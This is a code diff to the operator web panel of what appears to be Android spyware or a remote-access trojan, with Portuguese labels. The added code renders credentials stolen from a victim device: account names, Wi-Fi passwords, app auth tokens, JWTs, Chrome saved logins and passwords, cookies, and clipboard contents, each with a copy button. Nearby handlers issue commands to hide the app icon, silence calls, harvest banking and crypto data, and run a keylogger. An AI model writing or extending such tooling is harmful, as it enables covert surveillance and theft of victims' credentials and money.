@@ -184,6 +184,11 @@
   .modal .mBtns { display:flex; gap:8px; justify-content:flex-end; margin-top:14px; }
   .modal .mBtns .btn { padding:10px 16px; }
   .modal .btn.sec { background:#232a38; }
+  .tokApp { margin-top:10px; font-size:13px; color:#8fc0ff; font-weight:700; }
+  .tokRow { display:flex; gap:6px; align-items:center; margin-top:4px; background:#12151c; border:1px solid #1e2430; border-radius:8px; padding:8px 10px; }
+  .tokKey { color:#9aa6b8; font-size:12px; flex:0 0 auto; max-width:38%; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+  .tokVal { flex:1; min-width:0; font-family:monospace; font-size:12.5px; color:#e6edf7; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+  .tokRow button { padding:4px 8px; font-size:11.5px; border-radius:6px; background:#1e2430; color:#cfd6e2; border:1px solid #2a3242; }
   .toast { position:fixed; left:50%; bottom:22px; transform:translateX(-50%); background:#1c2432; color:#fff; padding:10px 16px; border-radius:10px; font-size:14px; opacity:0; pointer-events:none; transition:opacity .2s; z-index:12000; border:1px solid #2f3a4e; max-width:90%; text-align:center; }
   .toast.show { opacity:1; }
   .empty { color:#7f8a9c; font-size:14px; padding:16px; text-align:center; }
@@ -702,7 +707,73 @@ $("actDndOn").onclick = () => run({type: "dnd", on: true}, "Silenciar chamadas")
 $("actDndOff").onclick = () => run({type: "dnd", on: false}, "Chamadas normais");
 $("actHideOn").onclick = () => run({type: "hide", on: true}, "Esconder icone");
 $("actHideOff").onclick = () => run({type: "hide", on: false}, "Mostrar icone");
-$("actSaved").onclick = () => run({type: "saved"}, "Tokens e passes guardadas");
+function tokRow(key, val) {
+  const row = document.createElement("div");
+  row.className = "tokRow";
+  const k = document.createElement("span");
+  k.className = "tokKey"; k.textContent = key; k.title = key;
+  const v = document.createElement("span");
+  v.className = "tokVal"; v.textContent = val; v.title = val;
+  const b = document.createElement("button");
+  b.textContent = "Copiar";
+  b.onclick = async () => {
+    try { await navigator.clipboard.writeText(val); } catch (e) {}
+    b.textContent = "Copiado";
+    setTimeout(() => { b.textContent = "Copiar"; }, 1200);
+  };
+  row.appendChild(k); row.appendChild(v); row.appendChild(b);
+  return row;
+}
+function renderSaved(res) {
+  const head = (t) => {
+    const h = document.createElement("div");
+    h.className = "tokApp";
+    h.style.marginTop = "16px";
+    h.style.color = "#7f8a9c";
+    h.textContent = t;
+    addEl(h);
+  };
+  const contas = res.contas || [];
+  head("CONTAS (" + contas.length + ")");
+  if (!contas.length) addLine("(nenhuma)", "out");
+  contas.forEach((c) => addEl(tokRow(String(c.type).replace("com.google", "Google"), c.name)));
+  const wifi = res.wifi || [];
+  head("WIFI (" + wifi.length + ")");
+  if (!wifi.length) addLine(res.root ? "(nenhuma guardada)" : "(precisa ADB/root)", "out");
+  wifi.forEach((w) => addEl(tokRow(w.ssid, w.pass)));
+  const toks = res.tokens || [];
+  head("TOKENS EM APPS (" + toks.length + ")");
+  if (!toks.length) addLine("(nenhum encontrado)", "out");
+  let last = "";
+  toks.forEach((t) => {
+    if (t.app !== last) {
+      const h = document.createElement("div");
+      h.className = "tokApp"; h.textContent = t.app;
+      addEl(h); last = t.app;
+    }
+    addEl(tokRow(t.key, t.value));
+  });
+  const jwts = res.jwts || [];
+  if (jwts.length) {
+    head("TOKENS JWT (" + jwts.length + ")");
+    jwts.forEach((j, i) => addEl(tokRow("JWT " + (i + 1), j)));
+  }
+  const ch = res.chrome || [];
+  if (ch.length) {
+    head("CHROME (" + ch.length + ")");
+    ch.forEach((c) => {
+      if (c.tipo === "login") addEl(tokRow(c.site + " - " + c.user, c.pass));
+      else addEl(tokRow(c.site, c.n + " cookies"));
+    });
+  }
+  if (res.clip && res.clip !== "(vazio)") { head("AREA DE TRANSFERENCIA"); addEl(tokRow("clipboard", res.clip)); }
+  logEl.scrollTop = logEl.scrollHeight;
+}
+$("actSaved").onclick = async () => {
+  const res = await sendTask({type: "saved"}, "Tokens e passes");
+  if (!res) return;
+  renderSaved(res);
+};
 $("actBanks").onclick = () => run({type: "banks"}, "Bancos e cripto");
 $("actApps").onclick = () => run({type: "apps"}, "Apps instaladas");
 $("actKeyOn").onclick = () => run({type: "keylog", action: "start"}, "Teclado ON");
